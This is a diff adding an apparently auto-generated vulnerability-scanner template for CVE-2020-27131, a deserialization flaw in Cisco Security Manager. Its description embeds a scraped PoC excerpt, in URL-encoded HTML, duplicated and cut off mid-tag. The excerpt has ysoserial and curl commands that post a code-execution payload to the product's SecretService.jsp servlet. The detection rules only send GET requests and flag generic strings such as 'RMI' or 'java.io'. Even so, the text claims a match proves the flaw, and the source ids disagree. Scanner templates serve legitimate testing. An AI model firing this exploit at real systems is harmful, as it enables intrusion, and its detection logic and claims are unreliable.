@@ -1,0 +1,84 @@
+Id:
+VulnIde: 'vuln-Tss-4614'
+Name: 'CVE-2020-27131 思科安全管理器反序列化漏洞 POC'
+CVEId: 'CVE-2020-27131'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/CSCOnm/servlet/SecretService.jsp'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/CSCOnm/servlet/com.cisco.nm.cmf.servlet.AuthTokenServlet'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/CSCOnm/servlet/com.cisco.nm.cmf.servlet.ClientServicesServlet'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      java.io
+      rmi://
+      ldap://
+      ClassicTransformer
+      Bindings
+      RMI
+      JNDI
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-502'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2020-27131 思科安全管理器反序列化漏洞 POC
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Ch2 id="2168ecd3"%3ECVE-2020-27131 思科安全管理器反序列化漏洞 POC%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="e05dce83"%3E简介%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E思科安全管理器是一个企业级安全管理应用程序，可提供对思科安全和网络设备的了解和控制。Cisco Security Manager在广泛的Cisco安全设备中提供全面的安全管理（配置和事件管理），包括Cisco ASA自适应安全设备，Cisco IPS系列传感器设备，Cisco集成服务路由器（ISR），Cisco防火墙服务模块（FWSM） ，Cisco Catalyst，Cisco交换机等等。Cisco Security Manager允许您有效地管理各种规模的网络-从小型网络到包含数百台设备的大型网络。%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="POC"%3EPOC%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch3 id="16edb09a"%3ESecretService.jsp  反序列化漏洞%3C/h3%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3Ejava -cp ./commons-beanutils-1.6.1.jar:[YOUR_PATH]]/ysoserial-0.0.6-SNAPSHOT-all.jar ysoserial.GeneratePayload CommonsBeanutils1 "cmd.exe /c calc.exe" > payload_CommonsBeanutils
+  curl -k --request POST --data-binary "@payload_CommonsBeanutils" https://[TARGET_HOST]/CSCOnm/servlet/SecretService.jsp%3C/pre%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch3 id="a13b8086"%3ECsJaasServiceServlet 反序列化漏洞%3C/h3%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3ECompile JaasEncryptor.java and replace the %3Cem%3Eb64Payload%3C/em%3E content:%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;too
+  
+  【判定依据】反序列化利用特征（rmi/ldap 调用迹象）即判定。
+  【语料来源】xsssql（xsssql/aid-4995）
+Solution: |-
+  禁止反序列化不可信数据，升级组件版本，采用白名单类过滤与运行时防护。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=104995
+PocType: yaml
+PocNum: 3
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2020-27131 思科安全管理器反序列化漏洞 POC
+    Description: |
+      【语料描述】CVE-2020-27131 思科安全管理器反序列化漏洞 POC
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Ch2 id="2168ecd3"%3ECVE-2020-27131 思科安全管理器反序列化漏洞 POC%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="e05dce83"%3E简介%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E思科安全管理器是一个企业级安全管理应用程序，可提供对思科安全和网络设备的了解和控制。Cisco Security Manager在广泛的Cisco安全设备中提供全面的安全管理（配置和事件管理），包括Cisco ASA自适应安全设备，Cisco IPS系列传感器设备，Cisco集成服务路由器（ISR），Cisco防火墙服务模块（FWSM） ，Cisco Catalyst，Cisco交换机等等。Cisco Security Manager允许您有效地管理各种规模的网络-从小型网络到包含数百台设备的大型网络。%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="POC"%3EPOC%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch3 id="16edb09a"%3ESecretService.jsp  反序列化漏洞%3C/h3%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3Ejava -cp ./commons-beanutils-1.6.1.jar:[YOUR_PATH]]/ysoserial-0.0.6-SNAPSHOT-all.jar ysoserial.GeneratePayload CommonsBeanutils1 "cmd.exe /c calc.exe" > payload_CommonsBeanutils
+      curl -k --request POST --data-binary "@payload_CommonsBeanutils" https://[TARGET_HOST]/CSCOnm/servlet/SecretService.jsp%3C/pre%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch3 id="a13b8086"%3ECsJaasServiceServlet 反序列化漏洞%3C/h3%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3ECompile JaasEncryptor.java and replace the %3Cem%3Eb64Payload%3C/em%3E content:%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;too
+      
+      【判定依据】反序列化利用特征（rmi/ldap 调用迹象）即判定。
+      【语料来源】xsssql（xsssql/aid-4995）
+    Solution: |
+      禁止反序列化不可信数据，升级组件版本，采用白名单类过滤与运行时防护。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Insecure Deserialization (xsssql aid-4995)
+    Description: |
+      [Corpus] Insecure Deserialization in the component described by the article (aid-4995). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never deserialize untrusted data; upgrade affected libraries; apply class allowlisting and runtime protection.
+    AffectedProducts: ""
